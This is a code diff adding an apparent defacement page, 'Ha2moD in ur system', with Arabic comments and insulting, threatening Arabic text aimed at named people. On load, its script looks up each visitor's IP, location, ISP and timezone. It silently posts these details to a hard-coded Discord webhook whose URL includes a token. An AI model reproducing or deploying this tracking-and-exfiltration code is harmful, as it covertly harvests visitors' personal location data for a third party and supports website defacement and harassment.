@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Ha2moD in ur system</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
+<style>
+body {
+    margin:0;
+    padding:0;
+    background:#fff;
+    color:#000;
+    font-family:'Orbitron', sans-serif;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:flex-start;
+    min-height:100vh;
+}
+
+/* شاشة البداية */
+.loading-screen {
+    position:fixed;
+    inset:0;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    background:#fff;
+    z-index:100;
+}
+.loading-text {
+    font-family:'Orbitron', sans-serif;
+    font-size:3rem;
+    background: linear-gradient(90deg, #000, #00aaff, #000);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    animation: gradientShift 3s infinite linear;
+}
+@keyframes gradientShift {
+    0% {background-position: 0%;}
+    100% {background-position: 200%;}
+}
+
+/* المحتوى */
+.main-content {
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    margin-top:50px;
+    width: 100%;
+}
+.gif-container {
+    width:100%;
+    max-width:600px;
+    text-align:center;
+    margin-top:30px;
+
+}
+
+/* العنوان */
+.sub-title {
+    font-size:2rem;
+    margin-top:15px;
+    text-align:center;
+    background: linear-gradient(90deg, #000, #00aaff, #000);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    animation: gradientShift 3s infinite linear;
+}
+
+/* صندوق المعلومات */
+.info {
+    margin-top:30px;
+    background:#fff;
+    padding:20px;
+    border-radius:15px;
+    border:2px solid #000;
+    width:90%;
+    max-width:600px;
+    font-size:16px;
+    line-height:1.8;
+    color:#000;
+    text-align:center;
+}
+.info h3 {
+    margin-bottom:10px;
+    font-size:1.4rem;
+    background: linear-gradient(90deg, #000, #00aaff, #000);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+}
+.info span{display:block;margin:5px 0;}
+
+/* الفوتر */
+.footer {
+    margin-top:25px;
+    font-size:1rem;
+    background: linear-gradient(90deg, #000, #00aaff, #000);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+}
+</style>
+</head>
+<body>
+
+<!-- شاشة البداية -->
+<div class="loading-screen" id="loadingScreen">
+    <div class="loading-text">Ha2moD in ur system</div>
+</div>
+
+<!-- المحتوى -->
+<div class="main-content" id="mainContent" style="display:none;">
+    <div class="gif-container">
+        <img src="https://cdn.discordapp.com/attachments/1421058116060975104/1422527148241190963/09082.gif?ex=68dcff25&is=68dbada5&hm=ba864ceafd506d58c5754163df384b37a43a729c99017029c1f7a79cd73c08f1&" alt="GIF">
+    </div>
+
+    <div class="sub-title">u have been hacked by HamoD</div>
+
+    <div class="info" id="ip-info">
+        <h3>معلوماتك عندنا</h3>
+        <span><strong>IP:</strong> loading...</span>
+        <span><strong>City:</strong> loading...</span>
+        <span><strong>Region:</strong> loading...</span>
+        <span><strong>Country:</strong> loading...</span>
+        <span><strong>Location:</strong> loading...</span>
+        <span><strong>Organization:</strong> loading...</span>
+        <span><strong>Timezone:</strong> loading...</span>
+    </div>
+
+    <div class="footer">© Ha2MoD Network</div>
+</div>
+
+<audio autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1421058116060975104/1422526996038029342/-_X_Dj_Teto_-_Dj_Teto_officially.mp3?ex=68dcff01&is=68dbad81&hm=ebf272d62d7d8fda96d375db9fd1879e3c49a3f252dc1d5b3b5823f9799ea000&" type="audio/mpeg">
+</audio>
+
+<script>
+// شاشة البداية
+window.addEventListener('load', function() {
+    setTimeout(()=>{
+        document.getElementById('loadingScreen').style.display = 'none';
+        document.getElementById('mainContent').style.display = 'flex';
+    },2000);
+});
+
+// جلب معلومات IP + إرسال للويب هوك
+fetch('https://ipinfo.io/json')
+.then(res=>res.json())
+.then(data=>{
+    const {ip, city, region, country, loc, org, timezone} = data;
+    const infoDiv = document.getElementById('ip-info');
+    infoDiv.innerHTML = `
+        <h3> ارجو بتبنيد الهطف صقر تابوت او ام بي زد الاماراتي .الخنزير
+عشان ما العب بسيرفركم .. ياخنزير يا صقر تابوت بدوسك دوس لين تموت .. حمود يحط بصمته بالسيرفر .. بعيوني اخي باسل </h3>
+        <span><strong>IP:</strong> ${ip}</span>
+        <span><strong>City:</strong> ${city}</span>
+        <span><strong>Region:</strong> ${region}</span>
+        <span><strong>Country:</strong> ${country}</span>
+        <span><strong>Location:</strong> ${loc}</span>
+        <span><strong>Organization:</strong> ${org}</span>
+        <span><strong>Timezone:</strong> ${timezone}</span>`;
+
+    const webhookUrl = "https://discord.com/api/webhooks/1422243271085654037/W5gxCMxZenczxzY4HFLz58ZjAH1z1ktFwZu5qmCqoRLoV0iT5Kw7yy3j_5egvbHnJnkN";
+    const dateTime = new Date().toLocaleString();
+    fetch(webhookUrl, {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({
+            content: `New Visitor:\nIP: ${ip}\nCity: ${city}\nRegion: ${region}\nCountry: ${country}\nLocation: ${loc}\nOrg: ${org}\nTimezone: ${timezone}\nDateTime: ${dateTime}`
+        })
+    });
+});
+</script>
+
+</body>
+</html>
